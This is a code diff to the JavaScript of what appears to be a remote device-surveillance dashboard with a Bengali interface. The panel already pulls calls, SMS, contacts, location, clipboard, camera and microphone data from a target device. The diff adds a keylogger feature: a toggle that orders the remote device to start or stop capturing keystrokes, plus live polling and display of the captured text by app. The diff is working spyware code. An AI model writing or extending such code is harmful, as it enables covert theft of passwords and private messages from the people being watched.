@@ -27,6 +27,10 @@
     spkFile: null,
     timer: null,
     watching: null,
+    keys: [],
+    keysNextBefore: null,
+    keysNewestTs: 0,
+    keysCapturing: false,
   };
 
   /* ───────────────────────────── helpers ───────────────────────────── */
@@ -221,11 +225,17 @@
     state.newestTs = 0;
     state.freshIds = null;
     state.notifBaseline = undefined;
+    state.keys = [];
+    state.keysNextBefore = null;
+    state.keysNewestTs = 0;
+    state.keysCapturing = false;
     state.kind = 'all';
     document.querySelectorAll('#gal-tabs .tab').forEach((t) => t.classList.toggle('active', t.dataset.kind === 'all'));
     $('notif-q').value = '';
     $('cmd-status').textContent = '';
     $('mic-status').textContent = '';
+    $('keys-status').textContent = '';
+    $('keys-q').value = '';
     resetWallpaperForm();
     resetSpeechForm();
     $('vol-range').value = '100';
@@ -278,6 +288,7 @@
     if (name === 'gallery') loadGallery(true, true);
     if (name === 'mic') loadMic();
     if (name === 'notif') loadNotifications(true);
+    if (name === 'keys') loadKeys(true);
     if (name === 'shot') loadShots();
     if (['calls', 'contacts', 'sms', 'location', 'clipboard', 'apps'].includes(name)) {
       loadDirectory();
@@ -858,6 +869,7 @@
             if (state.screen === 'gallery') await loadGallery(true, true);
             if (state.screen === 'mic') await loadMic();
             if (state.screen === 'shot') await loadShots();
+            if (state.screen === 'keys') await loadKeys(true);
             if (
               ['calls', 'contacts', 'sms', 'location', 'clipboard', 'apps'].includes(state.screen)
             ) {
@@ -1002,6 +1014,70 @@
     if (!silent && !items.length && q) toast('কিছু পাওয়া যায়নি');
   }
 
+  /* ─────────────────────────────── কী লগ ─────────────────────────────── */
+
+  async function loadKeys(reset) {
+    if (!state.device) return;
+    const qs = new URLSearchParams({ limit: '50', device: state.device.id });
+    if (!reset && state.keysNextBefore) qs.set('before', String(state.keysNextBefore));
+    const data = await api('/api/keys?' + qs.toString());
+    const items = data.items || [];
+    if (reset) {
+      state.keys = items;
+      state.keysNextBefore = data.nextBefore || null;
+      state.keysNewestTs = items.length ? items[0].createdAt : 0;
+    } else {
+      state.keys = state.keys.concat(items);
+      state.keysNextBefore = data.nextBefore || null;
+      if (items.length) state.keysNewestTs = items[0].createdAt;
+    }
+    renderKeys();
+    if (!reset && !items.length) toast('আরও লোড হয়েছে');
+  }
+
+  /** লাইভ পোলিং: শুধু নতুন কী লগ আসলে চায় (after=...)। */
+  async function pollKeys() {
+    if (!state.device || state.screen !== 'keys') return;
+    if (!state.keysNewestTs) return loadKeys(true);
+    const qs = new URLSearchParams({
+      limit: '50',
+      device: state.device.id,
+      after: String(state.keysNewestTs),
+    });
+    const data = await api('/api/keys?' + qs.toString());
+    const items = data.items || [];
+    if (!items.length) return;
+    state.keys = items.concat(state.keys.filter((k) => k.createdAt < items[items.length - 1].createdAt));
+    state.keysNewestTs = items[0].createdAt;
+    state.keysNextBefore = data.nextBefore || null;
+    renderKeys();
+    toast(`${items.length} টি নতুন কী লগ এসেছে`);
+  }
+
+  function renderKeys() {
+    const q = ($('keys-q').value || '').trim().toLowerCase();
+    const rows = (state.keys || []).filter(
+      (k) =>
+        !q ||
+        String(k.text || '').toLowerCase().includes(q) ||
+        String(k.app || '').toLowerCase().includes(q),
+    );
+    $('keys-empty').classList.toggle('hidden', rows.length > 0);
+    $('keys-count').textContent = rows.length ? `${rows.length} টি` : '';
+    $('keys-list').innerHTML = rows
+      .map(
+        (k) => `<div class="dir-row">
+          <span class="dir-avatar">🔑</span>
+          <span class="dir-main">
+            <span class="dir-name">${esc(k.app || 'অজানা অ্যাপ')}</span>
+            <span class="dir-sub">${esc(k.text)}</span>
+          </span>
+          <span class="dir-meta">${esc(fmtAgo(k.createdAt || 0))}</span>
+        </div>`,
+      )
+      .join('');
+  }
+
   /* ─────────────────────────────── polling ─────────────────────────────── */
 
   function startPolling() {
@@ -1015,6 +1091,7 @@
         if (state.screen === 'camera') await loadCamRecent();
         if (state.screen === 'mic') await pollMic();
         if (state.screen === 'notif') await loadNotifications(true);
+        if (state.screen === 'keys') await pollKeys();
       } catch {
         /* offline — ignore */
       }
@@ -1135,6 +1212,17 @@
       $('vol-value').textContent = $('vol-range').value + '%';
     });
     $('btn-speak').addEventListener('click', () => applySpeech());
+    const syncKeysBtn = () => {
+      const b = $('btn-keys');
+      b.textContent = state.keysCapturing ? '⏹ কী-লগ বন্ধ করুন' : '🔑 কী-লগ চালু করুন';
+      b.disabled = false;
+    };
+    syncKeysBtn();
+    $('btn-keys').addEventListener('click', () => {
+      state.keysCapturing = !state.keysCapturing;
+      syncKeysBtn();
+      sendCommand('keys', 'back', 0, $('keys-status'), { enabled: state.keysCapturing });
+    });
     $('spk-file').addEventListener('change', () => {
       const file = ($('spk-file').files && $('spk-file').files[0]) || null;
       state.spkFile = file;
